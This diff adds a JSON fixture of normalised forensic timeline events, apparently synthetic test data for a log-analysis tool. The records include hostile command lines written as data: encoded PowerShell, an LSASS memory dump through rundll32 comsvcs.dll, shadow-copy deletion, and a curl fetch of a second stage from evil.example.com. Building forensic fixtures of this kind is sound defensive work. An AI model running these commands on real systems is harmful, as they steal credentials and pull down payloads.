@@ -1,0 +1,83 @@
+[
+  {
+    "timestamp": "2026-12-27T10:00:01+00:00",
+    "epoch": 1798365601.0,
+    "source": "conn.log",
+    "kind": "zeek",
+    "summary": "{'uid': 'C1', 'id.orig_h': '10.0.0.5', 'id.orig_p': '50000', 'id.resp_h': '203.0.113.99', 'id.resp_p': '443', 'proto': 'tcp'}",
+    "uid": "C1",
+    "id.orig_h": "10.0.0.5",
+    "id.orig_p": "50000",
+    "id.resp_h": "203.0.113.99",
+    "id.resp_p": "443",
+    "proto": "tcp"
+  },
+  {
+    "timestamp": "2026-12-27T10:00:01+00:00",
+    "epoch": 1798365601.0,
+    "source": "mft.csv",
+    "kind": "csv",
+    "summary": "alice",
+    "Filename": "payload.bin",
+    "User": "alice",
+    "Action": "create"
+  },
+  {
+    "timestamp": "2026-12-27T10:00:02+00:00",
+    "epoch": 1798365602.0,
+    "source": "sysmon.jsonl",
+    "kind": "jsonl",
+    "summary": "C:\\Windows\\System32\\powershell.exe | powershell -NoP -enc SQBFAFgA | CORP\\bob",
+    "Image": "C:\\Windows\\System32\\powershell.exe",
+    "CommandLine": "powershell -NoP -enc SQBFAFgA",
+    "User": "CORP\\bob"
+  },
+  {
+    "timestamp": "2026-12-27T10:00:03+00:00",
+    "epoch": 1798365603.0,
+    "source": "mft.csv",
+    "kind": "csv",
+    "summary": "bob",
+    "Filename": "shadow_copy_delete",
+    "User": "bob",
+    "Action": "execute"
+  },
+  {
+    "timestamp": "2026-12-27T10:00:04+00:00",
+    "epoch": 1798365604.0,
+    "source": "sysmon.jsonl",
+    "kind": "jsonl",
+    "summary": "C:\\Windows\\System32\\rundll32.exe | rundll32 comsvcs.dll, MiniDump 624 C:\\Temp\\lsass.dmp full | CORP\\bob",
+    "Image": "C:\\Windows\\System32\\rundll32.exe",
+    "CommandLine": "rundll32 comsvcs.dll, MiniDump 624 C:\\Temp\\lsass.dmp full",
+    "User": "CORP\\bob"
+  },
+  {
+    "timestamp": "2026-12-27T10:00:05+00:00",
+    "epoch": 1798365605.0,
+    "source": "events.xml",
+    "kind": "evtx",
+    "summary": "4688 | HOST01 | C:\\Windows\\System32\\powershell.exe | powershell -enc SQBFAFgA",
+    "EventID": "4688",
+    "Computer": "HOST01",
+    "NewProcessName": "C:\\Windows\\System32\\powershell.exe",
+    "CommandLine": "powershell -enc SQBFAFgA"
+  },
+  {
+    "timestamp": "2026-12-27T10:00:06.123000+00:00",
+    "epoch": 1798365606.123,
+    "source": "audit.log",
+    "kind": "auditd",
+    "summary": "argc=2 a0=\"curl\" a1=\"http://evil.example.com/stage2\"",
+    "audit.type": "EXECVE",
+    "raw": "type=EXECVE msg=audit(1798365606.123:42): argc=2 a0=\"curl\" a1=\"http://evil.example.com/stage2\""
+  },
+  {
+    "timestamp": "",
+    "epoch": "",
+    "source": "audit.log",
+    "kind": "syslog",
+    "summary": "Failed password for invalid user admin from 203.0.113.99",
+    "raw": "Dec 27 10:00:07 host sshd[123]: Failed password for invalid user admin from 203.0.113.99"
+  }
+]
